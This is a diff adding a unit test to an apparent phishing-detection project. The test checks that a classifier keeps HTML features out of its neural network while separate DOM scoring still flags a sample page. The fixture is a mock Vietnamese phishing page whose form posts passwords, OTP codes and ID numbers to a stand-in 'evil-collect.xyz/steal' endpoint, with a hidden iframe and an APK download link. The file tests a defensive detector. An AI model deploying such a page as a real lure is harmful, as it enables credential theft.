@@ -42,6 +42,52 @@ def test_dl_phishing_model_distinguishes_url_and_webpage_and_benign():
     assert len(fake_page["html_reasons"]) >= 2
 
 
+def test_html_features_zeroed_before_nn_when_trained_without_html():
+    """Prove that when trained_with_html=False, HTML features [8:15] never enter the NN."""
+    import numpy as np
+
+    clf = DLPhishingClassifier()
+    assert clf.loaded is True
+    assert clf.trained_with_html is False
+
+    captured_tabs = []
+    captured_nn_outputs = []
+    orig_forward = clf._forward_numpy
+
+    def spy_forward(url_ids, tab_vec):
+        captured_tabs.append(tab_vec.copy())
+        out = orig_forward(url_ids, tab_vec)
+        captured_nn_outputs.append(out)
+        return out
+
+    clf._forward_numpy = spy_forward
+
+    rich_html = (
+        "<html><head><title>Cổng xác thực tài khoản</title></head><body>"
+        "<form action='https://evil-collect.xyz/steal' method='post'>"
+        "<input type='password' name='pw'/> Nhập mã OTP và số thẻ CCCD ngay "
+        "</form><iframe style='display:none' src='x'></iframe>"
+        "<a href='app.apk'>Tải ứng dụng</a></body></html>"
+    )
+    url = "https://example-portal-check.com/login"
+
+    res_no_html = clf.predict(url, html_content=None)
+    res_with_html = clf.predict(url, html_content=rich_html)
+
+    assert len(captured_tabs) == 2
+    # HTML feature slots [8:15] (has_html, url_title_match, has_pwd, kw_ratio, ext_form, hidden_iframe, dl_link)
+    # must be strictly all zeros going into _forward_numpy in both calls
+    assert np.all(captured_tabs[0][8:15] == 0.0)
+    assert np.all(captured_tabs[1][8:15] == 0.0)
+    assert np.array_equal(captured_tabs[0], captured_tabs[1])
+    # Neural network outputs must be bit-for-bit identical regardless of HTML content
+    assert captured_nn_outputs[0] == captured_nn_outputs[1]
+    assert res_no_html["url_prob"] == res_with_html["url_prob"]
+    # Explicit DOM scoring still evaluates HTML outside the NN
+    assert res_with_html["html_prob"] > 0.5
+    assert len(res_with_html["html_reasons"]) >= 3
+
+
 def test_scam_detector_analyze_url_returns_friendly_fields():
     det = ScamDetector({})
     res = det.analyze_url("http://mbbank-xacthuc.vip/otp", html_content=FAKE_PHISHING_HTML)
